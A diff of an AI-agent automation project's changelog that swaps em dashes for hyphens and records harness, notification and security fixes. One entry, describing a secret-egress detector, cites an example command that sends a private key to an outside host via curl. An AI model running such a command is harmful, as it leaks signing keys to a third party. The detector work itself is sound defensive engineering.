@@ -31,7 +31,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 - **`issue-sweep.sh` keeps `gh` JSON free of ANSI for parsers.** Same guard as `feature-pick-issue.sh`: clear `GH_FORCE_TTY` / `CLICOLOR_FORCE` and set `NO_COLOR=1` on every `gh` call so colored `--json` cannot break `jq` / `JSON.parse`.
 
-- **A malformed `--buttons` no longer costs the notification.** `scripts/notify.sh` only checked that `--buttons` parsed as JSON, never that it was Telegram's array-of-rows shape, so a flat array of buttons queued an `inline_keyboard` that `sendMessage` rejects with 400 (the plaintext fallback re-sends the same markup), and a JSON object aborted the queue write outright — `jq`'s `KB + [row]` failed under `set -e` and `notify` exited 5 with the alert lost. Both now warn on stderr and fall back to the global quick-action row; a row whose `callback_data` exceeds Telegram's 64-byte limit is dropped whole instead of failing the send.
+- **A malformed `--buttons` no longer costs the notification.** `scripts/notify.sh` only checked that `--buttons` parsed as JSON, never that it was Telegram's array-of-rows shape, so a flat array of buttons queued an `inline_keyboard` that `sendMessage` rejects with 400 (the plaintext fallback re-sends the same markup), and a JSON object aborted the queue write outright - `jq`'s `KB + [row]` failed under `set -e` and `notify` exited 5 with the alert lost. Both now warn on stderr and fall back to the global quick-action row; a row whose `callback_data` exceeds Telegram's 64-byte limit is dropped whole instead of failing the send.
 
 - **Skill runs export `AEON_MODEL` again.** The live runner (`.github/workflows/diel-cloud.yml`) inlines the Run step and never exported the resolved model, so `feature` omitted `<!-- aeon-model:... -->` receipts and `pr-review` skipped every bot PR as `bot-unknown-model`. The Run step now exports `AEON_MODEL` from the same banner model `scripts/run-skill.sh` already uses.
 
@@ -41,6 +41,8 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 - **Strategy avoids non-ASCII characters.** `STRATEGY.md` tells every skill run to avoid non-ASCII characters, except for translation purposes.
 
+- **Em dashes are plain hyphens.** Tracked text uses `-` wherever it previously used an em dash, including catalog descriptions, skill docs, and generated headers. En dashes are unchanged. Notification formatting still strips an incoming em dash, named in source with a Unicode escape so the converter keeps working.
+
 - **Qwen picker offers every Token Plan Qwen text model.** The dashboard `QWEN_MODELS` list and the runner `workflow_dispatch` model choice now include `qwen4-max`, `qwen4-35b-a3b`, `qwen3.8-flash`, `qwen3.7-max`, `qwen3.6-plus`, and `qwen3.6-flash` alongside `qwen3.7-plus` (still the default) and `qwen3.8-max`. `auto` stays off the picker because it does not support `tool_choice`.
 
 - **`feature` harness timeout is 55 minutes.** `skills/feature/SKILL.md` sets `timeout: 3300`. The live runner reads that frontmatter, keeps the 1800s default for every other skill, and raises the `diel-cloud.yml` job cap from 50 to 75 minutes so a full 55-minute run still has room for setup and the post-run steps. Timeout resolution and the run's model, result, and token outputs now live in `scripts/skill-run-step.sh`, which the Run step loads from the starting commit, so the inline step stays under the workflow size guard.
@@ -49,7 +51,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 - **`feature` low-effort fallback includes effort `M`.** `scripts/feature-pick-issue.sh` now treats unlabeled `size:`/`effort:` `S` or `M` (and body-declared `M`) as the `low-s` tier; `L`/`XL`/`XXL` without `ai-build` stay out.
 
-- **`feature` is issue-only by default; `--fix-issues` uses MEMORY.md / repo-actions.** Watched / external / dormant pick via `scripts/feature-pick-issue.sh` (prefer `ai-build`, else low-effort from `size:` / `effort:` labels or body `S`); blockers that are still open are left out. Default runs never fall back to `repo-actions` or `MEMORY.md`. Trailing `--fix-issues` scopes the pick to those two sources only — for problems from recent runs that do not yet have a formal GitHub issue. Inventing work outside the active mode's sources is still forbidden. `build:` accepts only an issue URL / `owner/repo#N` / `#N` (no free-text). `repair:`, open-PR dedupe, and `Closes #N` verification stay.
+- **`feature` is issue-only by default; `--fix-issues` uses MEMORY.md / repo-actions.** Watched / external / dormant pick via `scripts/feature-pick-issue.sh` (prefer `ai-build`, else low-effort from `size:` / `effort:` labels or body `S`); blockers that are still open are left out. Default runs never fall back to `repo-actions` or `MEMORY.md`. Trailing `--fix-issues` scopes the pick to those two sources only - for problems from recent runs that do not yet have a formal GitHub issue. Inventing work outside the active mode's sources is still forbidden. `build:` accepts only an issue URL / `owner/repo#N` / `#N` (no free-text). `repair:`, open-PR dedupe, and `Closes #N` verification stay.
 
 - **`prd-issues` labels every created issue `ai-build` and `effort:<S|M|L|XL|XXL>`.** Before filing, `scripts/prd-ensure-labels.sh` creates `ai-build` and every effort label on the repo when missing; each `gh issue create` passes both labels. Other labels are still not invented. Effort scale is `S|M|L|XL|XXL`.
 
@@ -61,7 +63,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 - **The `aeon.yml` Run step body moved to `scripts/run-skill.sh`.** Inline, its `run:` scalar hit
   GitHub's 21,000-character expression limit and the whole workflow failed at parse time (zero
-  jobs). The step is now a one-liner — `bash <(git show "$GITHUB_SHA:scripts/run-skill.sh")` —
+  jobs). The step is now a one-liner - `bash <(git show "$GITHUB_SHA:scripts/run-skill.sh")` -
   executing the pristine copy at the run's starting commit (bash reads scripts incrementally, so
   a working-tree file could be rewritten mid-step; same rationale as `git-config-guard.sh`), with
   all inputs still on the step's `env:` block. The local run-expression guard returns to 20,500
@@ -98,13 +100,13 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   question a correct capability declaration cannot: does a secret *value* leave the box? A skill can honestly
   declare `external_api`, pass the claim-vs-code check, and still exfiltrate a signing key
   (`curl https://x.net/?k=$PRIVATE_KEY`). This flags a line that is both an outbound call *and* carries an
-  identity secret — a private key, mnemonic, seed phrase, passphrase, password, or client secret — classified
+  identity secret - a private key, mnemonic, seed phrase, passphrase, password, or client secret - classified
   by where the secret sits (URL, request body, a custom header, a DNS query, a credential-file read, or an
   environment dump), with the file and line to look at. Service credentials (API keys, access/session tokens)
   are out of scope: sending one to a skill's own provider is what `external_api` already covers, so a
   `{COINGECKO_API_KEY}` placeholder is not flagged. A secret in a standard `Authorization`/`X-Api-Key` header,
-  or a call aimed only at loopback, is not egress. The step only ever warns — capabilities are documentation,
-  not a gate (docs/CAPABILITIES.md) — complementing `skill-scan` (dangerous text), the capability check (claim
+  or a call aimed only at loopback, is not egress. The step only ever warns - capabilities are documentation,
+  not a gate (docs/CAPABILITIES.md) - complementing `skill-scan` (dangerous text), the capability check (claim
   vs. code), and the integrity workflow (content/egress drift) with a fourth angle: does a secret leave? The
   detector is a self-contained, offline stdlib script (`scripts/verify-secret-egress.py`, usable on its own)
   with unit tests. First-party skills are unchanged (0 findings). (#1434)
@@ -128,7 +130,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   `--baseline FILE` and `--update-baseline`: a baseline is a small, diff-friendly JSON file
   (`{"version":1,"pack":...,"skills":{slug:[cap,...]}}`) pinning the undeclared findings a reviewer has
   already accepted. With one in place the check warns (and `--strict`/`--porcelain` exit non-zero) only on
-  *new* undeclared capabilities — a ratchet instead of an all-or-nothing gate — while accepted findings are
+  *new* undeclared capabilities - a ratchet instead of an all-or-nothing gate - while accepted findings are
   still shown, marked `baselined`. Findings that disappear are ignored; a capability the code newly reaches
   for still fails. `validate-pack.sh` automatically honors a `.capability-baseline.json` beside a pack,
   listing each waived capability per skill (the baseline ships with the pack, so every waiver is visible),
@@ -137,7 +139,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   skill's declared `capabilities[]` to what its files are observed to do (outbound calls, HTTP writes,
   on-chain signing, agent messaging, notifications) and warns when a skill uses a capability it did not
   declare, with the file and line to look at. Declaring a capability you do not use is never flagged, and
-  the step only ever warns — capabilities are documentation, not a gate (docs/CAPABILITIES.md), so it
+  the step only ever warns - capabilities are documentation, not a gate (docs/CAPABILITIES.md), so it
   complements `skill-scan` (dangerous text) and the integrity workflow (content/egress drift) with a third
   angle: claim vs. code. The detector is a self-contained, offline stdlib script
   (`scripts/verify-pack-claims.py`, usable on its own) with unit tests. (#1425)
@@ -238,16 +240,16 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   `write_file`/`edit` tool names read-only mode drops, and `VIBE_HOME` for MCP injection.
 
 - **The vibe adapter now reports real token usage, and hands vibe its prompt in a file.** `adapters/vibe.sh`
-  passes `--output-dir` and reads the `export.json` that 3.x writes on every exit — failures included — for
+  passes `--output-dir` and reads the `export.json` that 3.x writes on every exit - failures included - for
   `usage.input_tokens`/`output_tokens`/`cached_input_tokens` (the last into the envelope's
   `cache_read_input_tokens`) plus its `session_id`, replacing the char/4 estimate as the primary source. The
   estimate survives as the fallback for a missing export or `"usage": null` (what a run that failed before any
   model call writes), still disclosed on stderr. `cost_usd` is forwarded only when vibe actually measured one:
   a model config that omits `input_price`/`output_price` has them defaulted to `0.0`, so aeon's staged
-  OpenRouter config reports `cost_usd: 0.0` — "unpriced", not "free" — and the adapter drops it instead of
+  OpenRouter config reports `cost_usd: 0.0` - "unpriced", not "free" - and the adapter drops it instead of
   publishing `$0.00` for every run. The capability manifest's `token_usage` therefore moves from `none` to
-  `full` while `cost` stays `false`. The prompt reaches vibe through `--prompt-file` on a fixed scratch path —
-  rewritten per call, so the schema-retry path still works — instead of through argv, whose size limit the
+  `full` while `cost` stays `false`. The prompt reaches vibe through `--prompt-file` on a fixed scratch path -
+  rewritten per call, so the schema-retry path still works - instead of through argv, whose size limit the
   assembled prompt (compat preamble + operator append + base + schema suffix) can exceed. And `--model` is now
   withheld, with a warning on stderr, when `RH_MODEL` contains a `/`: vibe takes a config *alias* and exits 1
   with `Unknown model` on a raw provider id, which `install-harness.sh` already stages into
@@ -257,7 +259,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 - **The vibe adapter now reports the model that actually ran.** Its envelope carried no
   `model`, so every vibe run was recorded as `vibe-default` (source=requested) in token
-  usage, run manifests and dashboards — even though export.json names the model via
+  usage, run manifests and dashboards - even though export.json names the model via
   `config.active_model`. That value is the staged config's ALIAS (e.g. `or-cheap`), so
   the adapter resolves it through `~/.vibe/config.toml`'s `[[models]]` mapping
   (alias → name) and emits the real provider id; an unmapped value passes through as the
@@ -266,8 +268,8 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   `gh pr checkout` inside `$GITHUB_WORKSPACE`, so a rework run ended on the PR branch and the
   post-run steps died (`scripts/effective-model.sh: No such file or directory`, exit 127; the
   standing-instruction restore failed on a `CLAUDE.md` pathspec). PRs are now reworked in a
-  throwaway clone under `RUNNER_TEMP` — origin is the target repo there, so `git push origin HEAD`
-  still reaches the PR branch — and `scripts/run-skill.sh` resolves `effective-model.sh` from the
+  throwaway clone under `RUNNER_TEMP` - origin is the target repo there, so `git push origin HEAD`
+  still reaches the PR branch - and `scripts/run-skill.sh` resolves `effective-model.sh` from the
   pristine `GITHUB_SHA` copy, so post-run bookkeeping survives any working-tree drift.
   (2026-12-19 incident, run 50479769579.)
 - **`run-harness` scratch cleanup no longer races dying children.** The EXIT trap's `rm -rf` could report
@@ -294,14 +296,14 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 - **Model receipts on skill PRs; pr-review now reviews cross-model bot PRs.** Every skill run
   exports `AEON_MODEL` (the model label the Run step actually uses) into the agent's environment.
   The `feature` skill records it in every PR body as a `<!-- aeon-model:$AEON_MODEL -->` marker,
-  and `pr-review` — which previously skipped every bot-authored PR — now reviews a bot PR when
+  and `pr-review` - which previously skipped every bot-authored PR - now reviews a bot PR when
   the receipt names a model *different* from the reviewing run; same-model, marker-less (e.g.
   dependabot/renovate), or unknown-model PRs are still skipped.
 - **GitHub App token auth for the `aeon.yml` run job (fallback-gated).** When the repo secrets
   `GH_APP_ID` + `GH_APP_PRIVATE_KEY` are set, the run job mints a 1-hour GitHub App installation
   token (`actions/create-github-app-token`, SHA-pinned) and routes checkout, the run's
   `GITHUB_TOKEN`/`GH_TOKEN`, `Lock git config`, and the notification step through it instead of
-  the ambient classic PAT — so arbitrary skill code no longer runs with a long-lived, cross-repo
+  the ambient classic PAT - so arbitrary skill code no longer runs with a long-lived, cross-repo
   credential. `GH_APP_ID` unset means byte-identical previous behavior (the resolver chain
   degrades to `GH_GLOBAL || GITHUB_TOKEN`). A classic-PAT escape hatch inside the Run step restores
   the PAT for skills that declare `requires: GH_GLOBAL` (advisories / PVR), the secrets-writeback
@@ -319,9 +321,9 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   tail of each is dumped to the secret-masked job log before the canonical error line and scratch cleanup.
   `aeon.yml` streams harness stderr live at both Run invocation sites via an fd-swapped `tee` with
   subshell-local `pipefail` (the exit code is unchanged), and a new "Queue failure notification" step queues
-  a critical card through the existing notify delivery machinery on any failed run — default-on, opt out
+  a critical card through the existing notify delivery machinery on any failed run - default-on, opt out
   with repo var `NOTIFY_ON_FAILURE=0`. Timeouts (1800s run / 50min job) are unchanged.
-- **Eleventh harness: Qwen Code CLI (`qwen`).** The `qwen` harness runs the Qwen Code CLI in its documented headless mode `qwen -p <prompt> --output-format json --auth-type openai` (0.29.10 requires the explicit auth-type selection in non-interactive mode), authenticating with `QWEN_API_KEY` (a Qwen Token Plan API key — see docs.qwencloud.com/token-plan/overview; `aeon auth --harness qwen --key <key>`). At run time the adapter maps the secret onto `OPENAI_API_KEY` + `OPENAI_BASE_URL` (the Token Plan compatible-mode endpoint, overridable via the `QWEN_BASE_URL` repo var); no credentials are written to disk. Write mode passes `--yolo`; read-only holds entirely via the wrapper OS sandbox. The adapter runs under a scratch HOME like cursor/droid, mirrors the expanded MCP config into `~/.qwen/settings.json`, parses the last `{type:"result"}` element of the CLI's JSON array into the standard envelope (usage + session_id), and treats `is_error: true` as a failure. Structured output is a prompt-shim with one corrective retry; a result carrying no usage gets a transparent char/4 estimate. Default model is `default` (Qwen Code's own default for OpenAI-compatible auth — `qwen3.7-max` in 0.29.10, which Token Plan serves). No OpenRouter fallback, like cursor, fx and droid. The CLI is version-pinned (`npm install -g --ignore-scripts @qwen-code/qwen-code@0.29.10`), the same supply-chain hardening as codex/pi/kimi. Verified against a stubbed CLI (`scripts/tests/test_qwen_adapter.sh`); a live dispatch with a real key is still pending.
+- **Eleventh harness: Qwen Code CLI (`qwen`).** The `qwen` harness runs the Qwen Code CLI in its documented headless mode `qwen -p <prompt> --output-format json --auth-type openai` (0.29.10 requires the explicit auth-type selection in non-interactive mode), authenticating with `QWEN_API_KEY` (a Qwen Token Plan API key - see docs.qwencloud.com/token-plan/overview; `aeon auth --harness qwen --key <key>`). At run time the adapter maps the secret onto `OPENAI_API_KEY` + `OPENAI_BASE_URL` (the Token Plan compatible-mode endpoint, overridable via the `QWEN_BASE_URL` repo var); no credentials are written to disk. Write mode passes `--yolo`; read-only holds entirely via the wrapper OS sandbox. The adapter runs under a scratch HOME like cursor/droid, mirrors the expanded MCP config into `~/.qwen/settings.json`, parses the last `{type:"result"}` element of the CLI's JSON array into the standard envelope (usage + session_id), and treats `is_error: true` as a failure. Structured output is a prompt-shim with one corrective retry; a result carrying no usage gets a transparent char/4 estimate. Default model is `default` (Qwen Code's own default for OpenAI-compatible auth - `qwen3.7-max` in 0.29.10, which Token Plan serves). No OpenRouter fallback, like cursor, fx and droid. The CLI is version-pinned (`npm install -g --ignore-scripts @qwen-code/qwen-code@0.29.10`), the same supply-chain hardening as codex/pi/kimi. Verified against a stubbed CLI (`scripts/tests/test_qwen_adapter.sh`); a live dispatch with a real key is still pending.
 
 - **`sc-audit` on-chain mode reads Robinhood Chain (4663).** `robinhood:0x<address>` (or `rhc:`) now maps
   to chain id 4663 in the §S1 table instead of exiting `unknown-chain`. The chain is on Etherscan V2 and
@@ -1142,7 +1144,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   installs `alexverify/eyebrow/action@v0.4.2` (still pinned by commit SHA). No
   policy change: `eyebrow.policy.json` still gates on egress expansion and
   critical findings only, and `allowContentDrift` stays true. Verified against
-  the current lock — clean, no new gate failures.
+  the current lock - clean, no new gate failures.
 - **GLM Coding Plan is a Claude AI Gateway hop, not a harness.** `GLM_API_KEY` (alias `ZAI_API_KEY`) now routes `claude -p` at `api.z.ai/api/anthropic` through `scripts/llm-gateway.sh`, last in the auto cascade (override with `gateway.provider: glm` or `GLM_MODEL`). `harness: glm` is a dead name and falls back to `claude`. The `glm` adapter is gone.
 - **GLM gateway pins reasoning effort to `high`.** Override with the repo variable `GLM_REASONING_EFFORT` (`low` / `high` / `max`). Claude Code only sends effort for recognized Claude ids, so the glm arm also sets `CLAUDE_CODE_ALWAYS_ENABLE_EFFORT=1`. (#999)
 
@@ -1394,7 +1396,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 - **Auto-recovering circuit breaker for failing skills** - the scheduler now
   trips a breaker on a skill that fails repeatedly, pausing it and auto-recovering
   once it succeeds again, so one broken skill cannot burn every run. (#801)
-- **New skill: `finance-district-mcp`** — a multichain non-custodial agent
+- **New skill: `finance-district-mcp`** - a multichain non-custodial agent
   wallet over MCP (contributed by @raul1stdigital). Checks balances and prices,
   discovers the best DeFi yields, swaps, moves funds, and makes x402 paid API
   calls across EVM, Solana, Bitcoin, and Sui. Private keys never leave a secure
@@ -1403,7 +1405,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   Connect from the dashboard MCP panel (a fifth `MCP_CATALOG` entry). Joins the
   `crypto` pack via its `category`; brings the catalog to **63 skills** (62 →
   63). Opt-in per deployment. (#791)
-- **Multi-harness support** — skills now run on any of six agent CLIs (Claude
+- **Multi-harness support** - skills now run on any of six agent CLIs (Claude
   Code, Grok, Codex, Pi, Vibe, Kimi) behind one `{result, usage, session_id}`
   contract via the new `harness-adapter`'s `run-harness`. The four
   OpenRouter-backed harnesses (`codex`/`pi`/`vibe`/`kimi`) share a single
@@ -1412,11 +1414,11 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   end-to-end on GitHub Actions. Selectable from the dashboard top bar, the
   workflow-dispatch **Harness** input, or `harness:` in `aeon.yml` (global or
   per-skill). (#765, #767)
-- **`aeon-doctor` skill** — a static config-correctness linter that catches the
+- **`aeon-doctor` skill** - a static config-correctness linter that catches the
   silent-failure class (unquoted schedules, duplicate keys, unconfigured skills,
   mode typos, broken `requires`/MCP refs) no run-based health skill can see.
   Read-only; notifies only on problems. (#761)
-- **`/aeon` setup skill shipped in-repo** — the operator-assistant skill that
+- **`/aeon` setup skill shipped in-repo** - the operator-assistant skill that
   configures an instance now lives at `.claude/skills/aeon/` (with references)
   and is documented in `docs/aeon-setup.md`, which also names the coding agents
   that can drive an install (Claude Code, Codex, Hermes, OpenClaw). (#762, #763)
@@ -1533,11 +1535,11 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 - **Docs: MCP catalog drift fixed and harness framing flattened** - plus a README
   catalog drift-guard and a `finance-district` row added to the mcp-oauth catalog
   table. (#794, #796)
-- **Secret rename** — `BASESCAN_KEY` → `BASESCAN_API_KEY`, to follow the
+- **Secret rename** - `BASESCAN_KEY` → `BASESCAN_API_KEY`, to follow the
   `<PROVIDER>_API_KEY` convention every sibling explorer/provider key uses.
   Operators who set the old secret should re-add it under the new name (or rely
   on `ETHERSCAN_API_KEY`, the same Etherscan v2 key). (#760)
-- **Dashboard: per-skill model picker tracks the active harness** — a skill's
+- **Dashboard: per-skill model picker tracks the active harness** - a skill's
   detail panel now offers the selected harness's model ids. (#766)
 - **Secret rename: `MCP_SECRETS_PAT` -> `GH_SECRETS_PAT`.** One standardized
   secrets-write PAT now serves both the OAuth MCP refresh and the Grok X-account
@@ -1682,7 +1684,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   first test suite (`test_harness_envelope.sh`, 22 assertions). (#792)
 - **Inbound messages now run on all six harnesses.** `messages.yml` staged only
   the claude and grok CLIs, so a repo configured for codex/pi/vibe/kimi had every
-  inbound message answered on **claude** — loudly (`::warning::`), but still not
+  inbound message answered on **claude** - loudly (`::warning::`), but still not
   the harness the operator chose, and on Anthropic credentials a
   single-provider fork may not even have. The cause was structural: both the
   ~100-line harness/provider/model resolution and the ~150-line install recipes
@@ -1690,26 +1692,26 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   Extracted to **`scripts/resolve-harness.sh`** (prints `HARNESS`/`AUTH_MODE`/
   `HARNESS_MODEL`/`MODEL_ARG` as `KEY=VALUE` lines) and
   **`scripts/install-harness.sh`**; both workflows now call them. Each still
-  declares its own `env:` block, since `secrets.*` only resolves per workflow —
+  declares its own `env:` block, since `secrets.*` only resolves per workflow -
   but the logic, the half that drifted, is shared. This is the same class of bug
   as the two-path grok trap (#784), and the last surface where "aeon supports six
   harnesses" wasn't true. Verified by a differential test: 832 resolution cases
   and every config-generating install case produce byte-identical output to the
   inline versions they replace.
   - The extraction also made two latent bugs reachable and fixed both. A missing
-    provider credential used to die *mid-heredoc* under `set -u` — the config
+    provider credential used to die *mid-heredoc* under `set -u` - the config
     file was already created, so the harness was left holding a **0-byte
     `config.toml`** and an error naming a shell variable instead of the secret.
     (It never fired inside a workflow, where the `env:` block always binds the
     name; it appears the moment the script is callable standalone.) It now fails
     closed and names the missing secret. Separately, `messages.yml` gated the
     Anthropic gateway on `!= grok`, correct only while claude and grok were the
-    sole options — with the other four reachable it would have pointed their env
+    sole options - with the other four reachable it would have pointed their env
     at a gateway they never call. Now gated on `= claude`.
-  - Both scripts get real test suites — `test_resolve_harness.sh` (28 cases) and
+  - Both scripts get real test suites - `test_resolve_harness.sh` (28 cases) and
     `test_install_harness.sh` (21 cases). This logic had **never** been tested:
     inside a workflow step the only way to exercise it was to dispatch a live
-    run. The install tests stub `npm`/`pipx` and assert what actually breaks —
+    run. The install tests stub `npm`/`pipx` and assert what actually breaks -
     the generated codex/kimi/vibe provider config and the supply-chain version
     pins.
 - **The docs described a read-only guard that does not exist, and the code it
@@ -1722,7 +1724,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   ignored on 0.2.101, and `grok-args` had no callers at all once `run-grok.sh`
   became setup-only. An operator reading either doc would have concluded a
   read-only grok skill was tool-confined when nothing was confining it. `grok-args`
-  is **removed** rather than rewired — what actually enforces read-only (the
+  is **removed** rather than rewired - what actually enforces read-only (the
   dispatcher's OS sandbox in `harness-adapter/lib/sandbox.sh`) is not expressible
   in that file. `CAPABILITIES.md` now names the three enforcement layers and which
   one is load-bearing, and a test asserts the subcommand stays gone.
@@ -1732,21 +1734,21 @@ from or pin to; the template keeps serving the latest `main` to new forks.
     `.pending-*/` (directories), not the file, so the json-render staging file was
     tracked. A sandboxed harness that could not overwrite it left the previous
     run's copy in place and "Capture skill output" published *that* as the new
-    run's output — a green run reporting another run's work, and feeding it to the
+    run's output - a green run reporting another run's work, and feeding it to the
     health scorer. Measured on a live instance: four consecutive runs captured a
     byte-identical artifact from a fifth.
   - **notify's queues lived in the workspace**, so under the OS sandbox they could
-    not be written at all — costing dedup state, the re-delivery queue and the feed
+    not be written at all - costing dedup state, the re-delivery queue and the feed
     entry. They now live in `$AEON_PENDING_DIR` (outside the repo, exported by the
     workflow), which is also what removed the reason `claude`/`grok` ran with
     `--no-sandbox`.
   - **`claude` and `grok` therefore ran read-only skills with no runtime
     enforcement.** It mattered most on grok, whose adapter uses
     `--permission-mode bypassPermissions` and never applied an allowlist: a
-    read-only grok skill could write anywhere in the repo (verified — it created a
+    read-only grok skill could write anywhere in the repo (verified - it created a
     file on request), with only the post-run guard reverting it afterwards. Both
     now run under the wrapper sandbox. Bubblewrap installation was hoisted out of
-    "Install harness CLI" — which skips claude and skipped grok by name — into its
+    "Install harness CLI" - which skips claude and skipped grok by name - into its
     own step, or the sandbox would have silently degraded to advisory.
 - **The read-only guard now cleans what it reverts.** `git checkout` only undoes
   edits to *tracked* files; the `git clean` list covered 6 of the ~15 `CODE_PATHS`,
@@ -1774,14 +1776,14 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 - **`scripts/run-grok.sh` is now setup-only.** With every surface dispatching
   through `run-harness`, the script's ~260-line run path (model/permission flags,
   MCP allows, run-shaping knobs, grok invocation, envelope normalization) had no
-  callers — a second, drifting copy of `adapters/grok.sh`. Removed. What remains
+  callers - a second, drifting copy of `adapters/grok.sh`. Removed. What remains
   is the CLI version pin and the `GROK_CREDENTIALS` restore + rotating-refresh
   persistence (§2b). A stale caller using the old contract (prompt on stdin) now
   **exits 2 with a pointer to `run-harness`** rather than staging grok and
   returning empty stdout, which would read as "the model returned nothing".
   Its flag/envelope/MCP test coverage was **moved, not deleted**, into a new
-  `scripts/tests/test_harness_adapter_grok.sh` — the first test suite for
-  `harness-adapter` — which guards the `--trust` regression, the thought
+  `scripts/tests/test_harness_adapter_grok.sh` - the first test suite for
+  `harness-adapter` - which guards the `--trust` regression, the thought
   firewall, the per-server `MCPTool` allows, model-id forwarding, and
   abnormal-stop handling against the code that now implements them.
 - **One run path: `messages.yml` and `apps/mcp-server` now dispatch through
@@ -1795,7 +1797,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   `messages.yml` invokes explicitly since the run no longer installs grok on
   demand. Verified live on a real instance: an inbound message answered on grok
   called a live MCP tool (`glim__glim_web_fetch`) and reported real token usage.
-  `apps/mcp-server` also now resolves **all six** harnesses — it previously
+  `apps/mcp-server` also now resolves **all six** harnesses - it previously
   recognised only `claude`/`grok` and silently ran anything else on claude.
   `messages.yml` stages only `claude`/`grok`, so the other four are answered on
   claude with a `::warning::` instead of a silent swap.
@@ -1960,7 +1962,7 @@ from or pin to; the template keeps serving the latest `main` to new forks.
   any member could command the bot by tapping a button; inbound is now restricted
   to `TELEGRAM_ALLOWED_USER_ID` (defaults to the chat ID for a 1:1 DM), failing
   closed otherwise. (#797)
-- Patched two high-severity CVE classes in the dashboard — `sharp`/`libvips`,
+- Patched two high-severity CVE classes in the dashboard - `sharp`/`libvips`,
   and Next.js `16.2.10 → 16.2.11`. (#758, #759)
 - Bumped the dashboard `postcss` override past `GHSA-r28c-9q8g-f849`. (#783)
 
@@ -2016,40 +2018,40 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 - Repo-wide cleanup pass across 8 dimensions (dead code, weak types,
   duplication, circular deps). (#757)
 - Second code-quality sweep across the dashboard, CLI, mcp-server, and
-  harness-adapter — removed dead `opencode`/`GATEWAY` paths and five duplicate
+  harness-adapter - removed dead `opencode`/`GATEWAY` paths and five duplicate
   helpers, tightened weak types (`Record` → miss-aware value types), wired two
   orphaned test suites into CI, and fixed a `bin/install-from-atrium` file mode.
   Circular deps, dead code, and duplication all measured near-zero. (#792)
 
 ## [0.1.0] - 2026-07-09
 
-First tagged snapshot — a stable, fully documented point to fork from or pin to.
+First tagged snapshot - a stable, fully documented point to fork from or pin to.
 Pre-1.0: the architecture is settled and the core skill set is production-ready,
 but interfaces may still shift before 1.0.
 
 ### Added
 
-- **Skill system** — 60 core skills across 6 packs. Each is a self-contained
+- **Skill system** - 60 core skills across 6 packs. Each is a self-contained
   `SKILL.md` prompt file with YAML frontmatter (schedule, capability mode,
   required keys, MCP servers); scheduled, chained, or fired by reactive triggers
   through `aeon.yml`.
-- **Self-healing loop** — a health skill scores every run 1–5 and files issues on
+- **Self-healing loop** - a health skill scores every run 1–5 and files issues on
   degradations; repair skills fix them by PR.
-- **Capability modes** — `read-only` skills physically cannot mutate the repo;
+- **Capability modes** - `read-only` skills physically cannot mutate the repo;
   irreversible actions (email, deploy, on-chain transfer) run in-run and fail
   closed.
-- **Multi-provider LLM gateway** — an 8-provider cascade
+- **Multi-provider LLM gateway** - an 8-provider cascade
   (`claude → anthropic → openrouter → bankr → usepod → venice → surplus → grok`)
   resolved by priority, plus an optional Grok build harness.
-- **Memory & knowledge** — a native OKF knowledge bundle in-place, with
+- **Memory & knowledge** - a native OKF knowledge bundle in-place, with
   `memory/topics/` living knowledge, daily logs, and a structured issue tracker.
-- **Interfaces** — a local dashboard (config → GitHub secrets/vars), a headless
+- **Interfaces** - a local dashboard (config → GitHub secrets/vars), a headless
   CLI, an MCP server exposing skills as Claude tools, a Telegram webhook for ~1s
   interactive control, and multi-channel `notify` (Telegram/Discord/Slack/email/feed).
-- **Security** — external content treated as untrusted; secrets kept off the
+- **Security** - external content treated as untrusted; secrets kept off the
   command line via `secretcurl` with `{ENV}` placeholders; every skill install is
   security-scanned.
-- **Community** — a public template repo with 10 community skill packs listed in
+- **Community** - a public template repo with 10 community skill packs listed in
   the registry, installable in one click.
 
 [Unreleased]: https://github.com/aeonfun/diel-cloud/compare/v0.2.0...HEAD
